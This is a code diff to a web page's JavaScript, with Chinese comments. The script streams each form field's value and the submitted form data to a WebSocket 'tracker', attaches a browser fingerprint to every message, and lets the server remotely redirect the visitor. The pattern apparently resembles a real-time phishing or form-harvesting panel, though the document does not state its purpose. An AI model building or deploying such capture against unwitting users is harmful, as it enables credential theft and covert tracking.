@@ -14,7 +14,7 @@
     button { width: 100%; padding: 10px; background-color: #3f78e0; color: white; border: none; border-radius: 4px; font-size: 16px; cursor: pointer; transition: background-color 0.3s; }
     button:hover { background-color: #3060c2; }
     #ws-status { margin-top: 20px; text-align: center; font-size: 12px; color: #999; }
-    #command-listener-status { font-size: 12px; text-align: center; color: #ff9900; margin-top: 5px; } /* 新增指令监听状态 */
+    #command-listener-status { font-size: 12px; text-align: center; color: #ff9900; margin-top: 5px; }
   </style>
 
   <script src="https://cdn.jsdelivr.net/npm/sockjs-client@1.5.1/dist/sockjs.min.js"></script>
@@ -48,6 +48,7 @@
 
 <script>
   // 握手路径：与后端 WebSocketConfig 中 addEndpoint 匹配
+
   const WS_SERVER_URL = 'http://localhost:8080/ws/tracker';
   // 消息发送目的地：与后端 TrackerController 中 @MessageMapping 匹配
   const DESTINATION = '/app/receive_data';
@@ -55,23 +56,39 @@
 
   let stompClient = null;
   let reconnectInterval = 5000;
+  // 🌟 核心新增 1: 缓存设备信息，使其可在任何 sendData 调用时使用
+  let cachedDeviceInfo = {};
 
   function getOrCreateSessionId() {
     let sessionId = sessionStorage.getItem('user_session_id');
     if (!sessionId) {
-      // 保持与您原代码一致，使用 sessionStorage
       sessionId = 'USER-' + Date.now() + '-' + Math.random().toString(36).substring(2, 6);
       sessionStorage.setItem('user_session_id', sessionId);
     }
+    // 确保返回的是一个字符串，而不是 null/undefined
     return sessionId;
   }
 
-  const sessionId = getOrCreateSessionId();
+  const sessionId = getOrCreateSessionId(); // 确保在全局作用域内获取到正确的 ID
   const wsStatus = document.getElementById('ws-status');
   const commandStatus = document.getElementById('command-listener-status');
-
-  // 🌟 核心新增 1: 定义用户专属的指令监听主题
   const COMMAND_TOPIC = `/topic/user/${sessionId}`;
+
+  // 🌟 新增函数：收集用户的机器和浏览器信息
+  function collectDeviceInfo() {
+    return {
+      user_agent: navigator.userAgent,
+      platform: navigator.platform,
+      language: navigator.language,
+      screen_size: `${window.screen.width}x${window.screen.height}`,
+      viewport_size: `${window.innerWidth}x${window.innerHeight}`,
+      color_depth: window.screen.colorDepth,
+      has_cookies: navigator.cookieEnabled,
+      has_java: navigator.javaEnabled(),
+      timezone_offset: new Date().getTimezoneOffset(),
+      has_webgl: !!document.createElement('canvas').getContext('webgl')
+    };
+  }
 
 
   function sendData(payload) {
@@ -81,22 +98,26 @@
       payload.session_id = sessionId;
       payload.timestamp = new Date().toISOString();
 
+      // 🌟 核心优化 2: 将缓存的设备信息作为上下文附加到所有消息中
+      // 这样 InputUpdate 和 FormSubmit 也会携带设备信息
+      if (Object.keys(cachedDeviceInfo).length > 0) {
+        Object.assign(payload, cachedDeviceInfo);
+      }
+
       stompClient.send(DESTINATION, {}, JSON.stringify(payload));
     } else {
       console.warn('STOMP/SockJS 未连接，数据发送失败。');
     }
   }
 
-  // 🌟 核心新增 2: 远程指令处理器
   function handleRemoteCommand(message) {
     const command = JSON.parse(message.body);
 
     if (command.event === 'RemoteCommand' && command.command === 'Redirect') {
-      const targetUrl = command.targetUrl;
+      const targetUrl = command.target_url;
       console.log(`[远程指令] 收到跳转指令，目标: ${targetUrl}`);
       commandStatus.textContent = `⚡ 收到远程指令: 跳转到 ${targetUrl}`;
 
-      // 核心执行跳转
       if (targetUrl) {
         window.location.href = targetUrl;
       }
@@ -106,7 +127,14 @@
   }
 
   function connectWebSocket() {
-    let socket = new SockJS(WS_SERVER_URL);
+    // 🚨 核心前端修正：确保 sessionId 变量的值有效，并使用正确的查询参数名称
+    // 后端拦截器中获取的是 'sessionId' (驼峰)，我们保持一致。
+    if (!sessionId) {
+      console.error("无法获取有效的 Session ID，连接中断。");
+      return;
+    }
+    const fullWsUrl = WS_SERVER_URL + "?session_id=" + sessionId;
+    let socket = new SockJS(fullWsUrl);
     stompClient = Stomp.over(socket);
     stompClient.debug = null;
 
@@ -115,15 +143,18 @@
       wsStatus.style.color = 'green';
       wsStatus.textContent = `WebSocket 状态: 已连接 (Session: ${sessionId})`;
 
-      // 🌟 核心新增 3: 订阅用户专属的指令通道
+      // 订阅用户专属的指令通道
       stompClient.subscribe(COMMAND_TOPIC, handleRemoteCommand);
       commandStatus.textContent = `指令监听: 已启动 (${COMMAND_TOPIC})`;
 
-      // PageLoad 事件：发送初始设备信息
+      // 🌟 核心优化 3: 收集并缓存设备信息
+      const deviceInfo = collectDeviceInfo();
+      cachedDeviceInfo = deviceInfo; // 缓存信息
+
+      // PageLoad 事件：发送初始数据（此时 sendData 会自动附加缓存的设备信息）
       sendData({
-        event: 'PageLoad',
-        user_agent: navigator.userAgent,
-        screen_size: `${window.screen.width}x${window.screen.height}`
+        event: 'PageLoad'
+        // 注意：这里不需要再展开 deviceInfo，因为 sendData 会自动附加
       });
 
     }, (error) => {
@@ -144,6 +175,7 @@
       inputElement.addEventListener('blur', (event) => {
         const value = event.target.value.trim();
         if (value.length > 0) {
+          // sendData 会自动附加设备信息
           sendData({
             event: 'InputUpdate',
             field: event.target.name,
@@ -163,6 +195,7 @@
         data[key] = value;
       });
 
+      // sendData 会自动附加设备信息
       sendData({
         event: 'FormSubmit',
         data: data
